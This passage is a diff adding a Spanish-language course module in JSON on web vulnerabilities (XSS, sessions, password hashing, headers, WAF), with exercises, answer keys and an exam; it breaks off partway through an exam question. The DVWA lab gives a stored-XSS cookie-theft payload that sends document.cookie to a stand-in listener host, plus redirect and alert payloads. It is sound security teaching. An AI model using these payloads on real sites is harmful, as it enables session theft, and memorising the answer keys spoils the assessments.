@@ -1,0 +1,1248 @@
+{
+  "order": 3,
+  "title": "Vulnerabilidades de aplicaciones web: detección y corrección",
+  "level": "Intermedio",
+  "estimatedMinutes": 210,
+  "summary": "Formularios e inyección del lado del servidor y del cliente, autenticación y autorización (Basic, TLS mutuo, JWT, OAuth 2.0 y OpenID Connect, roles), gestión segura de la sesión y ataques a la autenticación, Top 5 de OWASP y XSS, almacenamiento de contraseñas con KDF, cabeceras de seguridad (HSTS, CSP), CAPTCHA, limitación de intentos y WAF.",
+  "unit": "pps03",
+  "ce": [
+    "5023-RA3-a",
+    "5023-RA3-b",
+    "5023-RA3-c",
+    "5023-RA3-d",
+    "5023-RA3-e",
+    "5023-RA3-f",
+    "5023-RA3-g"
+  ],
+  "sources": [
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "1-5",
+      "covers": "Caso de Julián, entrada basada en formularios, inyección del lado del servidor y del cliente, parámetros bind (apartado 1.1)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "6-8",
+      "covers": "Autenticación y autorización: Basic, certificados, JWT, OAuth; REST y SOAP; autoevaluación (apartado 1.2)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "9-10",
+      "covers": "Vulnerabilidades web y Top 5 de OWASP (apartado 1.3)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "11-12",
+      "covers": "Almacenamiento seguro de contraseñas: cifrado, hash, sal, protocolos (apartado 1.4)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "13-15",
+      "covers": "Contramedidas: HSTS, CSP, CAPTCHA; autoevaluación (apartado 1.5)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "16-17",
+      "covers": "Seguridad de portales y aplicativos web: WAF (apartado 1.6)."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/Enunciado_PPS03_Tarea.pdf",
+      "pages": "1-6",
+      "covers": "Pruebas de XSS almacenado en DVWA (alerta, redirección, robo de cookie), preguntas 2.1-2.6 y criterios a-g del RA3."
+    },
+    {
+      "kind": "material",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/Examen para PPS03.pdf",
+      "pages": "1-5",
+      "covers": "Modelo de examen: 3 intentos de 10 preguntas."
+    },
+    {
+      "kind": "complementario",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PortSwigger_cheat-sheet.pdf",
+      "pages": "1-31",
+      "covers": "Vectores de XSS (consultado para las cargas de ejemplo)."
+    },
+    {
+      "kind": "correccion",
+      "file": "Puesta en Producción Segura/3-Detección y corrección de vulnerabilidades de aplicaciones web/PPS03_Detección y corrección de vulnerabilidades de aplicaciones web.pdf",
+      "pages": "6-8, 11-12, 16-17",
+      "covers": "OAuth es autorización (la autenticación la añade OpenID Connect); las contraseñas no se guardan con SHA ni MD5 sino con una KDF lenta con sal (scrypt, PBKDF2, bcrypt, Argon2); el cifrado asimétrico no es el método para almacenar contraseñas; el «modo aprendizaje» del WAF no sustituye a revisar las reglas."
+    },
+    {
+      "kind": "ampliacion",
+      "covers": "Gestión de sesiones (cookies HttpOnly/SameSite/Secure, fijación de sesión), Top 10 de 2025, CSP sin 'unsafe-inline', migración de hashes heredados, bloqueo temporal por cuenta y laboratorio del libro de firmas: contenido propio de CyberForge."
+    }
+  ],
+  "objectives": [
+    "Validar en el servidor la entrada de los formularios y distinguir validar, parametrizar y codificar la salida.",
+    "Detectar riesgos de inyección en el servidor (SQL) y en el cliente (XSS reflejado, almacenado y DOM) y corregirlos.",
+    "Gestionar la sesión del usuario con identificadores aleatorios, regeneración y cookies HttpOnly, Secure y SameSite.",
+    "Aplicar roles y comprobar la autorización en cada petición.",
+    "Guardar contraseñas con funciones de derivación lentas y sal (Argon2id, scrypt, bcrypt, PBKDF2) y migrar hashes antiguos.",
+    "Configurar el servidor web con HSTS, CSP y otras cabeceras, y frenar la automatización con límites de intentos, CAPTCHA y WAF."
+  ],
+  "sections": [
+    {
+      "id": "formularios",
+      "title": "Entrada basada en formularios",
+      "file": "01-formularios.md"
+    },
+    {
+      "id": "autenticacion",
+      "title": "Autenticación y autorización",
+      "file": "02-autenticacion.md"
+    },
+    {
+      "id": "sesiones",
+      "title": "Sesión y ataques a la autenticación",
+      "file": "03-sesiones.md"
+    },
+    {
+      "id": "vulnerabilidades",
+      "title": "Top 5 de OWASP y XSS",
+      "file": "04-vulnerabilidades.md"
+    },
+    {
+      "id": "contrasenas",
+      "title": "Almacenamiento seguro de contraseñas",
+      "file": "05-contrasenas.md"
+    },
+    {
+      "id": "contramedidas",
+      "title": "Contramedidas en el servidor web",
+      "file": "06-contramedidas.md"
+    },
+    {
+      "id": "waf",
+      "title": "WAF y resumen",
+      "file": "07-waf.md"
+    }
+  ],
+  "exercises": [
+    {
+      "id": "sae-formularios-criticos",
+      "type": "choice",
+      "prompt": "La entrada de datos mediante formularios no es un punto crítico de las aplicaciones web.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 1,
+      "explanation": "Todo proceso de introducción de datos debe revisarse, securizarse y monitorizarse: es uno de los principales vectores de ataque.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-a"
+      ]
+    },
+    {
+      "id": "sae-exposicion",
+      "type": "choice",
+      "prompt": "El riesgo de un aplicativo web viene condicionado por su exposición.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 0,
+      "explanation": "A mayor exposición, más peticiones y más probabilidad de ser atacado.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-b"
+      ]
+    },
+    {
+      "id": "sae-owasp-guias",
+      "type": "choice",
+      "prompt": "OWASP no evalúa el software, sino que proporciona guías e identifica riesgos, definiendo también controles de seguridad.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 0,
+      "explanation": "Su trabajo se centra en ayudar a entender los riesgos y su impacto.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-b"
+      ]
+    },
+    {
+      "id": "sae-cuadro-texto",
+      "type": "choice",
+      "prompt": "Un cuadro de texto NO es un elemento de un formulario.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 1,
+      "explanation": "Es uno de los elementos principales y, además, blanco habitual de ataques como el XSS.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-a"
+      ]
+    },
+    {
+      "id": "sae-software-suficiente",
+      "type": "choice",
+      "prompt": "El software seguro es suficiente para que nuestro aplicativo web esté protegido.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 1,
+      "explanation": "Hacen falta controles adicionales de software y de tecnología: cabeceras, límites, WAF…",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-f"
+      ]
+    },
+    {
+      "id": "sae-captcha",
+      "type": "choice",
+      "prompt": "Un CAPTCHA ayuda a prevenir que software malicioso ataque nuestro aplicativo web.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 0,
+      "explanation": "Separa el tráfico legítimo de personas de la actividad automática.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-g"
+      ]
+    },
+    {
+      "id": "sae-csp",
+      "type": "choice",
+      "prompt": "CSP ayuda a evitar los ataques de tipo XSS del lado del cliente.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 0,
+      "explanation": "Aporta una capa más: aunque exista la vulnerabilidad, el navegador no ejecuta el código inyectado si la política no lo permite.",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-b",
+        "5023-RA3-f"
+      ]
+    },
+    {
+      "id": "sae-hsts",
+      "type": "choice",
+      "prompt": "HSTS ayuda a prevenir los ataques de tipo Man-In-The-Middle.",
+      "options": [
+        "Verdadero",
+        "Falso"
+      ],
+      "answer": 0,
+      "explanation": "Su cometido principal es impedir que un atacante convierta una conexión HTTPS en HTTP (SSL stripping).",
+      "origin": "autoevaluacion",
+      "ce": [
+        "5023-RA3-f"
+      ]
+    },
+    {
+      "id": "tarea-xss-libro-firmas",
+      "type": "case",
+      "origin": "tarea",
+      "ce": [
+        "5023-RA3-a",
+        "5023-RA3-b",
+        "5023-RA3-c",
+        "5023-RA3-f"
+      ],
+      "kind": "Prueba de seguridad web",
+      "title": "XSS almacenado en el libro de firmas",
+      "prompt": "Julián prueba el libro de firmas de DVWA (módulo XSS Stored, nivel Low): consigue una alerta, una redirección y el robo de la cookie, y después tiene que explicar lo que ha hecho.",
+      "objective": "Explotar en un entorno controlado un XSS almacenado y razonar sobre su tipo, su persistencia y su corrección en el cliente y en el servidor.",
+      "context": "DVWA en modo **Low**. El formulario tiene un campo *Name* y un campo *Message* (con `maxlength=50` en el HTML). Los mensajes se guardan y se muestran a todos los que visitan el libro de firmas. La cookie de sesión `PHPSESSID` no tiene el atributo `HttpOnly`.",
+      "instructions": "Responde a cada decisión como lo harías en el documento de la tarea. El laboratorio «XSS, sesiones y contraseñas en el libro de firmas» reproduce la práctica en una máquina real, y además pide corregir la aplicación.",
+      "resources": "Secciones «Formularios», «Top 5 de OWASP y XSS», «Sesión» y «Contramedidas».",
+      "expected": "Cargas correctas para cada objetivo y respuestas justificadas a las preguntas 2.1 a 2.6.",
+      "criteria": [
+        "Identifica el XSS como inyección del lado del cliente frente a la SQL del lado del servidor.",
+        "Sitúa la carga en la base de datos y la califica de persistente.",
+        "Propone medidas en el servidor (codificar, validar) y en el cliente (CSP, HttpOnly) y explica por qué no basta el navegador.",
+        "Compara los controles de los niveles Low e Impossible."
+      ],
+      "questions": [
+        {
+          "id": "carga-alerta",
+          "type": "choice",
+          "prompt": "¿Qué mensaje muestra una alerta a cada visitante?",
+          "options": [
+            "<script>alert('XSS')</script>",
+            "alert('XSS')",
+            "<!-- alert('XSS') -->",
+            "javascript:alert('XSS')"
+          ],
+          "answer": 0,
+          "explanation": "Solo la etiqueta script hace que el navegador interprete el texto como código al mostrar el mensaje."
+        },
+        {
+          "id": "carga-cookie",
+          "type": "choice",
+          "prompt": "¿Qué carga envía la cookie a tu servidor (http://192.0.2.10:8080)?",
+          "options": [
+            "<script>document.cookie</script>",
+            "<script>new Image().src='http://192.0.2.10:8080/?c='+document.cookie</script>",
+            "<script>alert(document.cookie)</script>",
+            "<a href='http://192.0.2.10:8080'>cookie</a>"
+          ],
+          "answer": 1,
+          "explanation": "La petición de la imagen lleva la cookie en la URL; la alerta solo la muestra a la víctima."
+        },
+        {
+          "id": "maxlength",
+          "type": "choice",
+          "prompt": "La carga del robo de cookie supera los 50 caracteres del campo. ¿Qué te enseña poder saltarte el límite?",
+          "options": [
+            "Que DVWA tiene un fallo de diseño irrelevante",
+            "Que las limitaciones del lado del cliente (maxlength) no son controles de seguridad: la validación debe repetirse en el servidor",
+            "Que hay que usar mensajes más cortos",
+            "Que el navegador está desactualizado"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "tipo",
+          "type": "choice",
+          "prompt": "2.1. ¿Qué tipo de ataque es el XSS y en qué se diferencia de la inyección SQL?",
+          "options": [
+            "Ambos atacan la base de datos",
+            "El XSS es una inyección del lado del cliente: el código se ejecuta en el navegador de las víctimas; la SQL se ejecuta en el servidor contra la base de datos",
+            "El XSS es una denegación de servicio",
+            "La inyección SQL se ejecuta en el navegador"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "donde",
+          "type": "choice",
+          "prompt": "2.2. ¿Dónde se guardan los comandos escritos en el formulario?",
+          "options": [
+            "En la cookie del usuario",
+            "En la base de datos de la aplicación (tabla del libro de firmas), desde donde se sirven a cada visitante",
+            "En el registro del servidor web solamente",
+            "En la caché del navegador"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "persistencia",
+          "type": "choice",
+          "prompt": "2.3. ¿El XSS del apartado 1 es temporal o permanente?",
+          "options": [
+            "Temporal: solo afecta a quien envía el formulario",
+            "Permanente (almacenado): queda guardado y se ejecuta en cada visita hasta que se borre",
+            "Temporal: desaparece al cerrar el navegador",
+            "Depende del navegador"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "solo-navegador",
+          "type": "choice",
+          "prompt": "2.4. ¿Se podría evitar el XSS solo en el navegador?",
+          "options": [
+            "Sí, con un antivirus",
+            "No: CSP y HttpOnly reducen el impacto, pero el fallo está en que el servidor devuelve datos sin codificar y se corrige allí",
+            "Sí, desactivando JavaScript en todos los usuarios",
+            "Sí, con el filtro XSS del navegador"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "mejoras",
+          "type": "multi",
+          "prompt": "2.4. ¿Qué mejoras corrigen o mitigan el problema? (marca todas)",
+          "options": [
+            "Codificar la salida con htmlspecialchars/html.escape",
+            "Validar longitud y formato en el servidor",
+            "Cabecera CSP sin 'unsafe-inline'",
+            "Cookie de sesión HttpOnly",
+            "Aumentar el maxlength del HTML",
+            "Ocultar el formulario a los usuarios no registrados"
+          ],
+          "answer": [
+            0,
+            1,
+            2,
+            3
+          ]
+        },
+        {
+          "id": "impossible",
+          "type": "choice",
+          "prompt": "2.5. ¿Qué añade el nivel Impossible frente al Low?",
+          "options": [
+            "Nada: solo cambia el diseño",
+            "Token anti-CSRF, htmlspecialchars en nombre y mensaje y consulta preparada (PDO)",
+            "Un CAPTCHA",
+            "Un WAF integrado"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "riesgo",
+          "type": "choice",
+          "prompt": "2.6. ¿Por qué es un riesgo el formulario tal cual está?",
+          "options": [
+            "Porque cualquiera puede publicar código que se ejecuta en el navegador de todos los visitantes: robo de sesión, redirección a sitios maliciosos, suplantación del contenido",
+            "Porque es lento",
+            "Porque no tiene estilos",
+            "Porque admite mensajes largos"
+          ],
+          "answer": 0
+        }
+      ],
+      "solution": "**Cargas.** La alerta se consigue con `<script>alert('XSS')</script>` en el mensaje; la redirección, con `<script>location='https://www.google.com'</script>` (o un `meta refresh`); el robo de cookie, levantando un servidor que escuche (por ejemplo `python3 -m http.server 8080`) y publicando `<script>new Image().src='http://IP:8080/?c='+document.cookie</script>`. El límite de 50 caracteres se salta editando el atributo `maxlength` o enviando la petición con `curl`: las restricciones del cliente no son controles de seguridad.\n\n**Preguntas.** (2.1) El XSS es una inyección del lado del cliente: el código se ejecuta en el navegador de las víctimas, mientras que la SQL se ejecuta en el servidor. (2.2) Se guarda en la base de datos del libro de firmas. (2.3) Es permanente (almacenado). (2.4) En el servidor: codificar la salida y validar la entrada; en el cliente: CSP sin `unsafe-inline` y cookies `HttpOnly`. Solo en el navegador no se puede evitar: el fallo está en el servidor. (2.5) Low solo escapa para SQL; Impossible comprueba un token anti-CSRF, aplica `htmlspecialchars` y usa PDO. (2.6) Cualquiera puede publicar código que se ejecuta en el navegador de todos los visitantes."
+    },
+    {
+      "id": "cabecera-protege",
+      "type": "match",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-f",
+        "5023-RA3-c"
+      ],
+      "prompt": "Relaciona cada cabecera o atributo con el ataque que mitiga.",
+      "pairs": [
+        [
+          "Strict-Transport-Security",
+          "Degradación de HTTPS a HTTP (SSL stripping)"
+        ],
+        [
+          "Content-Security-Policy sin 'unsafe-inline'",
+          "Ejecución de scripts inyectados (XSS)"
+        ],
+        [
+          "Cookie HttpOnly",
+          "Lectura de la cookie de sesión desde JavaScript"
+        ],
+        [
+          "Cookie SameSite=Lax",
+          "Peticiones forjadas desde otro sitio (CSRF)"
+        ],
+        [
+          "X-Frame-Options: DENY",
+          "Clickjacking"
+        ],
+        [
+          "X-Content-Type-Options: nosniff",
+          "Interpretar un fichero subido como script"
+        ]
+      ],
+      "distractors": [
+        "Inyección SQL"
+      ],
+      "explanation": "Ninguna cabecera evita la inyección SQL: eso se corrige con consultas parametrizadas."
+    },
+    {
+      "id": "orden-sesion",
+      "type": "order",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-c"
+      ],
+      "prompt": "Ordena el ciclo de vida seguro de una sesión.",
+      "items": [
+        "Comprobar las credenciales (y el límite de intentos)",
+        "Generar un identificador nuevo con un generador criptográfico",
+        "Enviarlo en una cookie HttpOnly, Secure y SameSite",
+        "Autorizar cada petición con la sesión",
+        "Caducar la sesión por inactividad",
+        "Invalidarla en el servidor al cerrar sesión"
+      ],
+      "explanation": "El identificador se crea (o regenera) tras autenticar, para evitar la fijación de sesión, y se invalida en el servidor al salir."
+    },
+    {
+      "id": "escapar-menor",
+      "type": "input",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-b"
+      ],
+      "prompt": "Al codificar para HTML, ¿en qué se convierte el carácter `<`? Escribe la entidad.",
+      "answer": {
+        "patterns": [
+          "&lt;",
+          "&#0*60;",
+          "&#x0*3c;"
+        ]
+      },
+      "accepted": "&lt;",
+      "explanation": "`<` → `&lt;`; también `>` → `&gt;`, `&` → `&amp;`, `\"` → `&quot;` y `'` → `&#x27;`."
+    },
+    {
+      "id": "cookie-atributos",
+      "type": "multi",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-c"
+      ],
+      "prompt": "Una banca en línea servida por HTTPS envía `Set-Cookie: sid=8f3a…; Path=/`. ¿Qué atributos le faltan para una cookie de sesión segura? (marca todos)",
+      "options": [
+        "HttpOnly",
+        "Secure",
+        "SameSite=Lax o Strict",
+        "Domain=.banco.es",
+        "Max-Age con una caducidad corta"
+      ],
+      "answer": [
+        0,
+        1,
+        2,
+        4
+      ],
+      "explanation": "`Domain` amplía la cookie a todos los subdominios: es mejor omitirlo (o usar el prefijo `__Host-`)."
+    },
+    {
+      "id": "kdf-elegir",
+      "type": "choice",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-e"
+      ],
+      "prompt": "¿Qué opción es adecuada para guardar las contraseñas de la nueva banca en línea?",
+      "options": [
+        "SHA-256 con una sal común a todos los usuarios",
+        "AES-256 con la clave en el código",
+        "Argon2id con una sal aleatoria por contraseña",
+        "MD5 aplicado dos veces"
+      ],
+      "answer": 2,
+      "explanation": "Una KDF lenta con sal única; un hash rápido (aunque sea SHA-256) permite probar miles de millones de contraseñas por segundo, y el cifrado es reversible."
+    },
+    {
+      "id": "md5-identificar",
+      "type": "choice",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-e"
+      ],
+      "prompt": "En la tabla de usuarios aparece `5f4dcc3b5aa765d61d8327deb882cf99` (32 caracteres hexadecimales, igual para dos usuarios). ¿Qué indica?",
+      "options": [
+        "Un hash scrypt con sal",
+        "Probablemente MD5 sin sal: misma contraseña, mismo hash (es el MD5 de «password»)",
+        "Una contraseña cifrada con AES",
+        "Un JWT"
+      ],
+      "answer": 1,
+      "explanation": "32 hexadecimales y repetidos entre usuarios delatan un hash rápido sin sal; ese valor concreto es el MD5 de «password»."
+    },
+    {
+      "id": "codigo-xss",
+      "type": "choice",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-b"
+      ],
+      "prompt": "¿Qué línea introduce el XSS?\n\n```python\n1 nombre = form['nombre'].strip()\n2 if len(nombre) > 40: return error()\n3 bd.execute('INSERT INTO c VALUES (?)', (nombre,))\n4 html = f'<li>{nombre}</li>'\n```",
+      "options": [
+        "La 1",
+        "La 2",
+        "La 3",
+        "La 4"
+      ],
+      "answer": 3,
+      "explanation": "La 3 está bien parametrizada; la 4 mete el dato en HTML sin `html.escape`."
+    },
+    {
+      "id": "basic-auth",
+      "type": "choice",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-d"
+      ],
+      "prompt": "Ves en una captura `Authorization: Basic anVsaWFuOlNvbDIwMjQh`. ¿Qué es cierto?",
+      "options": [
+        "Está cifrado y es seguro aunque vaya por HTTP",
+        "Es Base64 de «julian:Sol2024!»: cualquiera que capture el tráfico la lee; solo es aceptable sobre HTTPS",
+        "Es un JWT firmado",
+        "Es un hash scrypt"
+      ],
+      "answer": 1,
+      "explanation": "Base64 es una codificación, no un cifrado."
+    },
+    {
+      "id": "oauth-oidc",
+      "type": "match",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-d"
+      ],
+      "prompt": "Relaciona cada mecanismo con su uso típico.",
+      "pairs": [
+        [
+          "OAuth 2.0",
+          "Autorización delegada: una app accede a tus datos en otro servicio"
+        ],
+        [
+          "OpenID Connect",
+          "Inicio de sesión único («Entrar con…») sobre OAuth 2.0"
+        ],
+        [
+          "TLS mutuo",
+          "Autenticación entre servicios con certificados"
+        ],
+        [
+          "JWT",
+          "Token firmado y autocontenido en una API REST"
+        ],
+        [
+          "Basic Auth",
+          "Usuario y contraseña en cada petición, para datos poco restringidos"
+        ]
+      ]
+    },
+    {
+      "id": "caso-fuerza-bruta",
+      "type": "case",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-g",
+        "5023-RA3-c"
+      ],
+      "kind": "Interpretación de registros",
+      "title": "¿Fuerza bruta o rociado de contraseñas?",
+      "prompt": "El SOC de la entidad te pasa un extracto del registro de inicios de sesión de la banca en línea y te pide que clasifiques el ataque y propongas la contramedida.",
+      "objective": "Interpretar registros de autenticación, distinguir tipos de ataque y elegir controles anti-automatización adecuados.",
+      "context": "La aplicación bloquea una cuenta 15 minutos tras 5 fallos seguidos. Nadie ha avisado de cuentas bloqueadas.",
+      "instructions": "Analiza el extracto y responde.",
+      "resources": "```text\n2026-03-02T03:14:05Z login FAIL usuario=amartin   ip=203.0.113.45\n2026-03-02T03:14:05Z login FAIL usuario=bgomez    ip=203.0.113.45\n2026-03-02T03:14:06Z login FAIL usuario=cruiz     ip=203.0.113.45\n… (1 240 líneas más: 1 240 usuarios distintos, una vez cada uno)\n2026-03-02T03:31:40Z login OK   usuario=pvidal    ip=203.0.113.45\n2026-03-02T03:31:41Z GET /cuentas/ES76…/movimientos usuario=pvidal ip=203.0.113.45\n```\nTodas las peticiones de esa IP prueban la contraseña `Primavera2026`.",
+      "expected": "Clasificación correcta, explicación de por qué el bloqueo por cuenta no saltó y controles adicionales.",
+      "criteria": [
+        "Reconoce el rociado de contraseñas (una contraseña, muchas cuentas).",
+        "Explica que el límite por cuenta no se alcanza.",
+        "Propone límites por IP y globales, MFA y política de contraseñas.",
+        "Indica la respuesta inmediata sobre la cuenta comprometida."
+      ],
+      "questions": [
+        {
+          "id": "tipo",
+          "type": "choice",
+          "prompt": "¿Qué tipo de ataque es?",
+          "options": [
+            "Fuerza bruta contra una cuenta",
+            "Rociado de contraseñas (password spraying)",
+            "Fijación de sesión",
+            "XSS reflejado"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "por-que",
+          "type": "choice",
+          "prompt": "¿Por qué no se bloqueó ninguna cuenta?",
+          "options": [
+            "Porque el bloqueo estaba desactivado",
+            "Porque cada cuenta recibió un solo intento: el límite por cuenta (5) nunca se alcanza",
+            "Porque el atacante usó HTTPS",
+            "Porque la IP es interna"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "controles",
+          "type": "multi",
+          "prompt": "¿Qué controles lo habrían frenado? (marca todos)",
+          "options": [
+            "Límite de intentos por IP y global",
+            "MFA",
+            "Rechazar contraseñas comunes o filtradas al crearlas",
+            "CAPTCHA adaptativo ante volumen anómalo",
+            "Aumentar el bloqueo por cuenta a 60 minutos"
+          ],
+          "answer": [
+            0,
+            1,
+            2,
+            3
+          ]
+        },
+        {
+          "id": "inmediata",
+          "type": "choice",
+          "prompt": "¿Qué haces primero con la cuenta pvidal?",
+          "options": [
+            "Nada, el acceso fue correcto",
+            "Invalidar sus sesiones, forzar el cambio de contraseña, revisar las operaciones realizadas y avisar al cliente",
+            "Borrar el registro",
+            "Bloquear la IP y olvidarlo"
+          ],
+          "answer": 1
+        }
+      ],
+      "solution": "Es un **rociado de contraseñas**: una contraseña común (`Primavera2026`) contra 1 243 cuentas desde una IP, un intento por cuenta. El bloqueo por cuenta no salta porque ninguna recibe 5 fallos. Lo frenan límites **por IP y globales**, **MFA**, rechazar contraseñas comunes o filtradas y un **CAPTCHA adaptativo** ante el volumen anómalo; alargar el bloqueo por cuenta no cambia nada. La cuenta `pvidal` está comprometida: se invalidan sus sesiones, se fuerza el cambio de contraseña, se revisan las operaciones (el atacante ya consultó movimientos) y se avisa al cliente; la IP se bloquea y el caso se gestiona como incidente."
+    },
+    {
+      "id": "caso-cabeceras",
+      "type": "case",
+      "origin": "cyberforge",
+      "ce": [
+        "5023-RA3-f",
+        "5023-RA3-c"
+      ],
+      "kind": "Análisis de configuración",
+      "title": "Revisión de las cabeceras de la banca en línea",
+      "prompt": "Antes de la salida a producción, Julián revisa la respuesta del servidor y la configuración de nginx.",
+      "objective": "Analizar una configuración de servidor web, detectar los errores y proponer la configuración correcta.",
+      "context": "La aplicación se sirve por HTTPS. Su JavaScript está en ficheros propios; no usa marcos ni recursos de terceros.",
+      "instructions": "Revisa las cabeceras y responde.",
+      "resources": "```http\nHTTP/2 200\nserver: nginx/1.18.0 (Ubuntu)\ncontent-security-policy: default-src *; script-src 'self' 'unsafe-inline'\nset-cookie: sid=Zx9…; Path=/; Domain=.banco.example\nx-powered-by: PHP/7.4.3\n```",
+      "expected": "Lista de errores y cabeceras corregidas.",
+      "criteria": [
+        "Detecta que la CSP no frena el XSS.",
+        "Detecta la cookie sin atributos.",
+        "Detecta la divulgación de versiones.",
+        "Detecta la ausencia de HSTS y propone la configuración corregida."
+      ],
+      "questions": [
+        {
+          "id": "csp",
+          "type": "choice",
+          "prompt": "¿Qué problema tiene la CSP?",
+          "options": [
+            "Ninguno",
+            "'unsafe-inline' permite ejecutar scripts inyectados y default-src * admite cualquier origen: no protege del XSS",
+            "Es demasiado estricta",
+            "Debería ir en una etiqueta meta"
+          ],
+          "answer": 1
+        },
+        {
+          "id": "faltan",
+          "type": "multi",
+          "prompt": "¿Qué falta o sobra? (marca todo lo que hay que cambiar)",
+          "options": [
+            "Falta Strict-Transport-Security",
+            "La cookie necesita HttpOnly, Secure y SameSite, y sin Domain",
+            "server y x-powered-by revelan versiones",
+            "Falta X-Content-Type-Options: nosniff",
+            "Sobra el código 200"
+          ],
+          "answer": [
+            0,
+            1,
+            2,
+            3
+          ]
+        },
+        {
+          "id": "directiva",
+          "type": "input",
+          "prompt": "Escribe la directiva de nginx que oculta la versión en la cabecera Server.",
+          "answer": {
+            "patterns": [
+              "server_tokens\\s+off;?"
+            ]
+          },
+          "accepted": "server_tokens off;"
+        }
+      ],
+      "solution": "La CSP con `default-src *` y `'unsafe-inline'` no protege: debe ser al menos `default-src 'self'; object-src 'none'; frame-ancestors 'none'` (los scripts ya están en ficheros propios). La cookie necesita `HttpOnly; Secure; SameSite=Lax` y no debe llevar `Domain` (mejor el prefijo `__Host-`). Faltan `Strict-Transport-Security: max-age=31536000; includeSubDomains`, `X-Content-Type-Options: nosniff` y `Referrer-Policy`. Las versiones se ocultan con `server_tokens off;` en nginx y `expose_php = Off` en PHP (y PHP 7.4 está sin soporte: hay que actualizarlo)."
+    }
+  ],
+  "assessment": {
+    "passScore": 70,
+    "size": 15,
+    "questions": [
+      {
+        "id": "e1-top1",
+        "type": "choice",
+        "prompt": "¿Cuál es el TOP1 de OWASP?",
+        "options": [
+          "Pérdida de control de acceso",
+          "Inyección",
+          "XSS",
+          "Denegación de servicio"
+        ],
+        "answer": 0,
+        "explanation": "En 2021 (y en 2025) el primer riesgo es la pérdida del control de acceso.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-d"
+        ]
+      },
+      {
+        "id": "e1-no-elemento",
+        "type": "choice",
+        "prompt": "¿Cuál de los siguientes NO es un elemento clásico de un formulario?",
+        "options": [
+          "Checkbox",
+          "Botón",
+          "Reconocimiento facial",
+          "Campo de texto"
+        ],
+        "answer": 2,
+        "explanation": "Los elementos clásicos son cajas de texto, listas, casillas, botones y desplegables.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-a"
+        ]
+      },
+      {
+        "id": "e1-waf-cloud",
+        "type": "choice",
+        "prompt": "Los WAF son entorno de cloud.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 1,
+        "explanation": "Hay WAF físicos (appliance), módulos del servidor y servicios en la nube.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f",
+          "5023-RA3-g"
+        ]
+      },
+      {
+        "id": "e1-contramedidas",
+        "type": "choice",
+        "prompt": "Podemos ayudar a la seguridad del software añadiendo contramedidas tanto a nivel de sistemas como de software adicional, como CAPTCHA.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "El software seguro no basta; las contramedidas añaden capas.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-g"
+        ]
+      },
+      {
+        "id": "e1-robo-sesion-lado",
+        "type": "choice",
+        "prompt": "¿De qué lado se suelen producir los ataques de robo de sesión?",
+        "options": [
+          "De ninguno de los anteriores",
+          "Del lado del servidor",
+          "Del lado del aplicativo",
+          "Del lado del cliente"
+        ],
